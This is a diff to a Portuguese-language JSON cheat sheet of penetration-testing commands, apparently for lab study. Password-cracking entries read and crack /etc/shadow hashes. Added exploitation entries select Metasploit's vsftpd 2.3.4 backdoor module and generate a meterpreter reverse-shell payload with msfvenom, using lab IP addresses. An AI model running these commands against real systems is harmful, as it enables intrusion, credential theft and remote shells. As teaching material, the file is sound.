@@ -73,5 +73,11 @@
   {"comando": "unshadow", "descricao": "Junta /etc/passwd e /etc/shadow no formato do John", "exemplo": "sudo unshadow /etc/passwd /etc/shadow > hashes.txt", "categoria": "Senhas"},
   {"comando": "john --rules", "descricao": "Quebra hashes criando variações das palavras da lista", "exemplo": "john --wordlist=/usr/share/wordlists/rockyou.txt --rules hashes.txt", "categoria": "Senhas"},
   {"comando": "hashcat -m", "descricao": "Quebra hashes de um tipo específico usando a GPU", "exemplo": "hashcat -m 1800 hashes.txt /usr/share/wordlists/rockyou.txt", "categoria": "Senhas"},
-  {"comando": "hashid", "descricao": "Tenta descobrir o tipo de um hash", "exemplo": "hashid '$1$xyz$abc'", "categoria": "Senhas"}
+  {"comando": "hashid", "descricao": "Tenta descobrir o tipo de um hash", "exemplo": "hashid '$1$xyz$abc'", "categoria": "Senhas"},
+  {"comando": "searchsploit", "descricao": "Procura exploits na base Exploit-DB, offline", "exemplo": "searchsploit vsftpd 2.3.4", "categoria": "Exploração"},
+  {"comando": "msfconsole", "descricao": "Abre o console do Metasploit Framework", "exemplo": "msfconsole", "categoria": "Exploração"},
+  {"comando": "use (msf)", "descricao": "Seleciona um módulo no Metasploit", "exemplo": "use exploit/unix/ftp/vsftpd_234_backdoor", "categoria": "Exploração"},
+  {"comando": "set RHOSTS", "descricao": "Define o alvo de um módulo do Metasploit", "exemplo": "set RHOSTS 192.168.56.101", "categoria": "Exploração"},
+  {"comando": "meterpreter", "descricao": "Payload avançado do Metasploit, com menu de comandos", "exemplo": "set PAYLOAD linux/x86/meterpreter/reverse_tcp", "categoria": "Exploração"},
+  {"comando": "msfvenom", "descricao": "Gera um payload como arquivo", "exemplo": "msfvenom -p linux/x86/meterpreter/reverse_tcp LHOST=192.168.56.102 LPORT=4444 -f elf -o payload.elf", "categoria": "Exploração"}
 ]
